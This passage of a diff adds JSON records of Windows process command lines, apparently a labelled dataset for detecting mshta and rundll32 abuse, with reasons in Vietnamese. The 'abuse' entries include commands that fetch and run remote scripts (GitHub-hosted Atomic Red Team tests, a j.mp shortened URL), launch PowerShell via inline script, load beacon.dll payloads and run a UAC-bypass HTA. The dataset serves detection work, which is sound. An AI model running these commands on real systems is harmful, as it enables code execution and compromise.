+   "command": "\"C:\\Windows\\System32\\mshta.exe\" \"about:<hta:application><script language=\"JScript.Compact\">a=new%%20ActiveXObject(\"WScript.Shell\");a.Run(\"powershell.exe%%20-nop"
+  },
+  {
+   "guid": "{7901BC46-5373-6008-8006-00000000A301}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "Atomic Test Harness và Atomic cho T1218.005",
+   "command": "\"C:\\Windows\\System32\\mshta.exe\" \"about:<hta:application><script language=\"VBScript\">Close(Execute(\"CreateObject(\"\"Wscript.Shell\"\").Run%%20\"\"powershell.exe%%20-n"
+  },
+  {
+   "guid": "{7901BC46-5382-6008-8306-00000000A301}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "Atomic Test Harness và Atomic cho T1218.005",
+   "command": "\"C:\\Windows\\System32\\mshta.exe\" \"C:\\Users\\Administrator\\Downloads\\AtomicTestHarnesses-master\\AtomicTestHarnesses-master\\TestHarnesses\\Test.hta\""
+  },
+  {
+   "guid": "{7901BC46-538F-6008-8D06-00000000A301}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "Atomic Test Harness và Atomic cho T1218.005",
+   "command": "\"C:\\Windows\\System32\\mshta.exe\" \"C:\\Users\\Administrator\\Downloads\\AtomicTestHarnesses-master\\AtomicTestHarnesses-master\\TestHarnesses\\Test.hta\""
+  },
+  {
+   "guid": "{7901BC46-53D1-6008-A006-00000000A301}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "Atomic Test Harness và Atomic cho T1218.005",
+   "command": "\"C:\\Windows\\system32\\mshta.exe\" \"https://raw.githubusercontent.com/redcanaryco/atomic-red-team/24549e3866407c3080b95b6afebf78e8acd23352/atomics/T1218.005/src/T1"
+  },
+  {
+   "guid": "{7901BC46-53E3-6008-A806-00000000A301}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "Atomic Test Harness và Atomic cho T1218.005",
+   "command": "C:\\Windows\\System32\\mshta.exe -Embedding"
+  },
+  {
+   "guid": "{7901BC46-5457-6008-BD06-00000000A301}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "Atomic Test Harness và Atomic cho T1218.005",
+   "command": "\"C:\\Temp\\notepad.exe\" \"javascript:a=new ActiveXObject(\"WScript.Shell\");a.Run(\"powershell.exe%%20-nop%%20-Command%%20Write-Host%%20709e55a1-0ea3-4b31-91f6-147a69"
+  },
+  {
+   "guid": "{7901BC46-5466-6008-C006-00000000A301}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "Atomic Test Harness và Atomic cho T1218.005",
+   "command": "\"C:\\Temp\\notepad.exe\" \"C:\\Users\\Administrator\\Downloads\\AtomicTestHarnesses-master\\AtomicTestHarnesses-master\\TestHarnesses\\Test.hta\""
+  },
+  {
+   "guid": "{7901BC46-54A4-6008-CA06-00000000A301}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "Atomic Test Harness và Atomic cho T1218.005",
+   "command": "C:\\Windows\\System32\\mshta.exe -Embedding"
+  },
+  {
+   "guid": "{7901BC46-55CB-6008-F306-00000000A301}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "Atomic Test Harness và Atomic cho T1218.005",
+   "command": "\"C:\\Windows\\SysWOW64\\mshta.exe\" \"C:\\Users\\Administrator\\Downloads\\AtomicTestHarnesses-master\\AtomicTestHarnesses-master\\TestHarnesses\\Test.hta\" {1E460BD7-F1C3-4"
+  },
+  {
+   "guid": "{7901BC46-55FA-6008-FD06-00000000A301}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "Atomic Test Harness và Atomic cho T1218.005",
+   "command": "\"C:\\temp\\notepad.exe\" \"\\\\WIN-DC-283\\C$\\Users\\Administrator\\Downloads\\AtomicTestHarnesses-master\\AtomicTestHarnesses-master\\TestHarnesses\\Test.hta\""
+  },
+  {
+   "guid": "{732C744F-3235-6010-C5A2-00000000A301}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "Atomic Test Harness và Atomic cho T1218.005",
+   "command": "\"C:\\Windows\\System32\\mshta.exe\" \"C:\\Users\\Administrator\\Test.hta\""
+  },
+  {
+   "guid": "{732C744F-323A-6010-C8A2-00000000A301}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "Atomic Test Harness và Atomic cho T1218.005",
+   "command": "\"C:\\Windows\\SysWOW64\\mshta.exe\" \"C:\\Users\\Administrator\\Test.hta\" {1E460BD7-F1C3-4B2E-88BF-4E770A288AF5}{1E460BD7-F1C3-4B2E-88BF-4E770A288AF5} "
+  },
+  {
+   "guid": "{732C744F-3254-6010-D0A2-00000000A301}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "Atomic Test Harness và Atomic cho T1218.005",
+   "command": "\"C:\\Windows\\system32\\mshta.exe\" \"C:\\Users\\Administrator\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\T1218.005.hta\""
+  },
+  {
+   "guid": "{732C744F-3269-6010-E0A2-00000000A301}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "Atomic Test Harness và Atomic cho T1218.005",
+   "command": "\"C:\\Windows\\system32\\mshta.exe\" c:\\temp\\test.hta"
+  }
+ ],
+ "EX4-S085": [
+  {
+   "guid": "{9014E149-04AA-5FC5-EB00-000000009101}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Atomic và beacon.dll cho T1218.011, gồm bản đổi tên",
+   "command": "rundll32.exe  javascript:\"\\..\\mshtml,RunHTMLApplication \";document.write();GetObject(\"script:https://raw.githubusercontent.com/redcanaryco/atomic-red-team/maste"
+  },
+  {
+   "guid": "{9014E149-05D6-5FC5-5C01-000000009101}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Atomic và beacon.dll cho T1218.011, gồm bản đổi tên",
+   "command": "rundll32  vbscript:\"\\..\\mshtml,RunHTMLApplication \"+String(CreateObject(\"WScript.Shell\").Run(\"calc.exe\"),0) "
+  },
+  {
+   "guid": "{9014E149-0702-5FC5-D001-000000009101}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Atomic và beacon.dll cho T1218.011, gồm bản đổi tên",
+   "command": "rundll32.exe  advpack.dll,LaunchINFSection C:\\AtomicRedTeam\\atomics\\T1218.011\\src\\T1218.011.inf,DefaultInstall_SingleUser,1, "
+  },
+  {
+   "guid": "{9014E149-0703-5FC5-D601-000000009101}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Atomic và beacon.dll cho T1218.011, gồm bản đổi tên",
+   "command": "rundll32.exe  setupapi.dll,InstallHinfSection DefaultInstall 128 .\\C:\\AtomicRedTeam\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf "
+  },
+  {
+   "guid": "{9014E149-0703-5FC5-D401-000000009101}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Atomic và beacon.dll cho T1218.011, gồm bản đổi tên",
+   "command": "rundll32.exe  syssetup.dll,SetupInfObjectInstallAction DefaultInstall 128 .\\C:\\AtomicRedTeam\\atomics\\T1218.011\\src\\T1218.011_DefaultInstall.inf "
+  },
+  {
+   "guid": "{9014E149-0703-5FC5-D201-000000009101}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Atomic và beacon.dll cho T1218.011, gồm bản đổi tên",
+   "command": "rundll32.exe  ieadvpack.dll,LaunchINFSection C:\\AtomicRedTeam\\atomics\\T1218.011\\src\\T1218.011.inf,DefaultInstall_SingleUser,1, "
+  },
+  {
+   "guid": "{1AADB668-6316-601C-710B-00000000A301}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Atomic và beacon.dll cho T1218.011, gồm bản đổi tên",
+   "command": "\"C:\\Temp\\notrundll32.exe\""
+  },
+  {
+   "guid": "{D700CDCA-C071-6022-A6A1-00000000A301}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Atomic và beacon.dll cho T1218.011, gồm bản đổi tên",
+   "command": "c:\\windows\\system32\\rundll32.exe  C:\\payloads\\beacon.dll,Start"
+  },
+  {
+   "guid": "{D700CDCA-C082-6022-A8A1-00000000A301}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Atomic và beacon.dll cho T1218.011, gồm bản đổi tên",
+   "command": "c:\\temp\\notrundll32.exe  C:\\payloads\\beacon.dll,Start"
+  },
+  {
+   "guid": "{D700CDCA-C094-6022-B2A1-00000000A301}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Atomic và beacon.dll cho T1218.011, gồm bản đổi tên",
+   "command": "c:\\windows\\system32\\rundll32.exe  C:\\payloads\\beacon.dll,StartW"
+  },
+  {
+   "guid": "{D700CDCA-C0BF-6022-B7A1-00000000A301}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Atomic và beacon.dll cho T1218.011, gồm bản đổi tên",
+   "command": "c:\\temp\\notrundll32.exe  C:\\payloads\\beacon.dll,StartW"
+  },
+  {
+   "guid": "{D700CDCA-C0C9-6022-C1A1-00000000A301}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Atomic và beacon.dll cho T1218.011, gồm bản đổi tên",
+   "command": "c:\\windows\\system32\\rundll32.exe  C:\\payloads\\beacon.dll,Start"
+  },
+  {
+   "guid": "{D700CDCA-C0D2-6022-C6A1-00000000A301}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Atomic và beacon.dll cho T1218.011, gồm bản đổi tên",
+   "command": "c:\\temp\\notrundll32.exe  C:\\payloads\\beacon.dll,Start"
+  },
+  {
+   "guid": "{D700CDCA-C0D9-6022-C7A1-00000000A301}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Atomic và beacon.dll cho T1218.011, gồm bản đổi tên",
+   "command": "c:\\windows\\system32\\rundll32.exe  C:\\payloads\\beacon.dll,StartW"
+  },
+  {
+   "guid": "{D700CDCA-C0DF-6022-C8A1-00000000A301}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Atomic và beacon.dll cho T1218.011, gồm bản đổi tên",
+   "command": "c:\\temp\\notrundll32.exe  C:\\payloads\\beacon.dll,StartW"
+  },
+  {
+   "guid": "{D700CDCA-C0E7-6022-CAA1-00000000A301}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Atomic và beacon.dll cho T1218.011, gồm bản đổi tên",
+   "command": "c:\\windows\\system32\\rundll32.exe  C:\\payloads\\beacon.dll,DllRegisterServer"
+  },
+  {
+   "guid": "{D700CDCA-C0EE-6022-CCA1-00000000A301}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Atomic và beacon.dll cho T1218.011, gồm bản đổi tên",
+   "command": "c:\\temp\\notrundll32.exe  C:\\payloads\\beacon.dll,DllRegisterServer"
+  },
+  {
+   "guid": "{D700CDCA-C0F4-6022-CDA1-00000000A301}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Atomic và beacon.dll cho T1218.011, gồm bản đổi tên",
+   "command": "c:\\windows\\system32\\rundll32.exe  C:\\payloads\\beacon.dll,DllRegisterServer"
+  },
+  {
+   "guid": "{D700CDCA-C0FA-6022-CEA1-00000000A301}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Atomic và beacon.dll cho T1218.011, gồm bản đổi tên",
+   "command": "c:\\temp\\notrundll32.exe  C:\\payloads\\beacon.dll,DllRegisterServer"
+  },
+  {
+   "guid": "{D700CDCA-CF94-6022-9CA3-00000000A301}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Atomic và beacon.dll cho T1218.011, gồm bản đổi tên",
+   "command": "rundll32.exe  c:\\payloads\\beacon.dll,Start"
+  },
+  {
+   "guid": "{D700CDCA-CFF8-6022-A4A3-00000000A301}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Atomic và beacon.dll cho T1218.011, gồm bản đổi tên",
+   "command": "C:\\Windows\\system32\\rundll32.exe"
+  }
+ ],
+ "EX4-S108": [
+  {
+   "guid": "{5EBD8912-79C2-6151-EB77-00000000FC01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "dịch vụ AppX",
+   "command": "rundll32.exe AppXDeploymentExtensions.OneCore.dll,ShellRefresh"
+  },
+  {
+   "guid": "{5EBD8912-79C4-6151-EE77-00000000FC01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{5EBD8912-79C4-6151-ED77-00000000FC01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{5EBD8912-79C8-6151-F277-00000000FC01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenAdmin"
+  },
+  {
+   "guid": "{5EBD8912-79C9-6151-F377-00000000FC01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenUser"
+  },
+  {
+   "guid": "{5EBD8912-7A81-6151-1978-00000000FC01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  }
+ ],
+ "EX4-S109": [
+  {
+   "guid": "{39BD8DE3-7093-60CA-050D-00000000D101}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe shell32.dll,SHCreateLocalServerRunDll {c82192ee-6cb5-4bc0-9ef0-fb818773790a} -Embedding"
+  }
+ ],
+ "EX4-S115": [
+  {
+   "guid": "{5EBD8912-D026-6152-D526-00000000FD01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  }
+ ],
+ "EX4-S116": [
+  {
+   "guid": "{24818591-62B9-60E8-B700-00000000D001}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{24818591-62B9-60E8-B600-00000000D001}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{24818591-62BA-60E8-C500-00000000D001}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenAdmin"
+  },
+  {
+   "guid": "{24818591-62BA-60E8-B800-00000000D001}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "dịch vụ AppX",
+   "command": "rundll32.exe AppXDeploymentExtensions.OneCore.dll,ShellRefresh"
+  },
+  {
+   "guid": "{24818591-62BB-60E8-C600-00000000D001}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenUser"
+  },
+  {
+   "guid": "{C2350C16-62CE-60E8-FB00-00000000CF01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "dịch vụ AppX",
+   "command": "rundll32.exe AppXDeploymentExtensions.OneCore.dll,ShellRefresh"
+  },
+  {
+   "guid": "{C2350C16-62D0-60E8-0001-00000000CF01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{C2350C16-62D0-60E8-FF00-00000000CF01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{C2350C16-62D5-60E8-0601-00000000CF01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenAdmin"
+  },
+  {
+   "guid": "{C2350C16-62D6-60E8-0701-00000000CF01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenUser"
+  },
+  {
+   "guid": "{24818591-630D-60E8-2201-00000000D001}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  },
+  {
+   "guid": "{C2350C16-63FC-60E8-0603-00000000CF01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  }
+ ],
+ "EX4-S118": [
+  {
+   "guid": "{E1BD9FC2-8179-609D-4851-00000000BB01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{E1BD9FC2-8179-609D-4751-00000000BB01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{E1BD9FC2-817A-609D-4E51-00000000BB01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenUser"
+  },
+  {
+   "guid": "{E1BD9FC2-817A-609D-4D51-00000000BB01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenAdmin"
+  },
+  {
+   "guid": "{E1BD9FC2-817A-609D-4C51-00000000BB01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "dịch vụ AppX",
+   "command": "rundll32.exe AppXDeploymentExtensions.OneCore.dll,ShellRefresh"
+  }
+ ],
+ "EX4-S119": [
+  {
+   "guid": "{C7A9AC19-48EF-609D-4101-00000000BA01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "dịch vụ AppX",
+   "command": "rundll32.exe AppXDeploymentExtensions.OneCore.dll,ShellRefresh"
+  },
+  {
+   "guid": "{C7A9AC19-48F1-609D-4501-00000000BA01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{C7A9AC19-48F1-609D-4401-00000000BA01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{C7A9AC19-48F5-609D-4A01-00000000BA01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenAdmin"
+  },
+  {
+   "guid": "{C7A9AC19-48F6-609D-4B01-00000000BA01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenUser"
+  },
+  {
+   "guid": "{C7A9AC19-4E83-609D-2805-00000000BA01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  }
+ ],
+ "EX4-S121": [
+  {
+   "guid": "{8057F119-2FF1-60EC-0F0A-00000000DB01}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "UAC bypass: mmc sinh mshta mở EVIL.hta",
+   "command": "C:\\Windows\\SysWOW64\\mshta.exe C:\\Users\\Public\\EVIL.hta"
+  },
+  {
+   "guid": "{8057F119-307C-60EC-300A-00000000DB01}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "UAC bypass: mmc sinh mshta mở EVIL.hta",
+   "command": "C:\\Windows\\SysWOW64\\mshta.exe C:\\Users\\Public\\EVIL.hta"
+  },
+  {
+   "guid": "{8057F119-3169-60EC-5A0A-00000000DB01}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "UAC bypass: mmc sinh mshta mở EVIL.hta",
+   "command": "C:\\Windows\\SysWOW64\\mshta.exe C:\\Users\\Public\\EVIL.hta"
+  },
+  {
+   "guid": "{8057F119-3243-60EC-810A-00000000DB01}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "UAC bypass: mmc sinh mshta mở EVIL.hta",
+   "command": "C:\\Windows\\SysWOW64\\mshta.exe C:\\Users\\Public\\EVIL.hta"
+  }
+ ],
+ "EX4-S129": [
+  {
+   "guid": "{266CAFBE-64C8-6064-AB00-00000000AE01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "dịch vụ AppX",
+   "command": "rundll32.exe AppXDeploymentExtensions.OneCore.dll,ShellRefresh"
+  },
+  {
+   "guid": "{266CAFBE-64CB-6064-AF00-00000000AE01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{266CAFBE-64CB-6064-AE00-00000000AE01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{266CAFBE-64CF-6064-B300-00000000AE01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenAdmin"
+  },
+  {
+   "guid": "{266CAFBE-64D0-6064-B400-00000000AE01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenUser"
+  },
+  {
+   "guid": "{266CAFBE-64FE-6064-1201-00000000AE01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  }
+ ],
+ "EX4-S135": [
+  {
+   "guid": "{FF3F299A-9FB2-6076-1705-00000000AE01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "dịch vụ AppX",
+   "command": "rundll32.exe AppXDeploymentExtensions.OneCore.dll,ShellRefresh"
+  },
+  {
+   "guid": "{FF3F299A-9FB5-6076-1B05-00000000AE01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{FF3F299A-9FB5-6076-1A05-00000000AE01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "ie4uinit di trú cache",
+   "command": "C:\\Windows\\system32\\RunDll32.exe C:\\Windows\\system32\\migration\\WininetPlugin.dll,MigrateCacheForUser /m /0"
+  },
+  {
+   "guid": "{FF3F299A-9FBA-6076-2005-00000000AE01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenUser"
+  },
+  {
+   "guid": "{FF3F299A-9FBA-6076-1F05-00000000AE01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "cấu hình IE khi đăng nhập",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\iesetup.dll\",IEHardenAdmin"
+  },
+  {
+   "guid": "{FF3F299A-AC5C-6076-E808-00000000AE01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "custom action của bộ cài MSI",
+   "command": "rundll32.exe \"C:\\Windows\\Installer\\MSIADF1.tmp\",zzzzInvokeManagedCustomActionOutOfProc SfxCA_4894671 26613 SetupConfigCustomAction!Squirrel.SetupConfigCustomAct"
+  },
+  {
+   "guid": "{FF3F299A-AC5E-6076-EA08-00000000AE01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "custom action của bộ cài MSI",
+   "command": "rundll32.exe \"C:\\Windows\\Installer\\MSIB4F7.tmp\",zzzzInvokeManagedCustomActionOutOfProc SfxCA_4896156 26619 SetupConfigCustomAction!Squirrel.SetupConfigCustomAct"
+  },
+  {
+   "guid": "{FF3F299A-B025-6076-140B-00000000AE01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe C:\\Windows\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  },
+  {
+   "guid": "{FF3F299A-B082-6076-260B-00000000AE01}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Excel sinh rundll32 nạp Holed.fisk",
+   "command": "rundll32 ..\\Holed.fisk,StartW"
+  },
+  {
+   "guid": "{FF3F299A-B60B-6076-E90B-00000000AE01}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "Excel sinh rundll32 nạp Holed.fisk",
+   "command": "rundll32 ..\\Holed.fisk,StartW"
+  }
+ ],
+ "EX4-S136": [
+  {
+   "guid": "{A7A01FEF-EC0C-607E-370E-00000000BB01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "custom action của bộ cài MSI",
+   "command": "rundll32.exe \"C:\\Windows\\Installer\\MSIAA62.tmp\",zzzzInvokeManagedCustomActionOutOfProc SfxCA_13806718 26613 SetupConfigCustomAction!Squirrel.SetupConfigCustomAc"
+  },
+  {
+   "guid": "{A7A01FEF-EC0F-607E-3A0E-00000000BB01}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "custom action của bộ cài MSI",
+   "command": "rundll32.exe \"C:\\Windows\\Installer\\MSIB3E8.tmp\",zzzzInvokeManagedCustomActionOutOfProc SfxCA_13808859 26619 SetupConfigCustomAction!Squirrel.SetupConfigCustomAc"
+  },
+  {
+   "guid": "{A7A01FEF-EC4F-607E-6A0F-00000000BB01}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "PowerPoint sinh mshta mở URL rút gọn",
+   "command": "\"mshta\"\"https:\\\\j.mp\\obi3zfngcbyc56rcegve\""
+  },
+  {
+   "guid": "{A7A01FEF-EC5E-607E-6D0F-00000000BB01}",
+   "binary": "mshta",
+   "label": "abuse",
+   "reason": "PowerPoint sinh mshta mở URL rút gọn",
+   "command": "\"mshta\"\"https:\\\\j.mp\\obi3zfngcbyc56rcegve\""
+  }
+ ],
+ "EX4-S139": [
+  {
+   "guid": "{72106695-B53D-63D3-2504-00000000BD02}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "custom action của bộ cài MSI",
+   "command": "rundll32.exe \"C:\\Windows\\Installer\\MSI84AA.tmp\",zzzzInvokeManagedCustomActionOutOfProc SfxCA_6587656 1821 SetupConfigCustomAction!Squirrel.SetupConfigCustomActi"
+  },
+  {
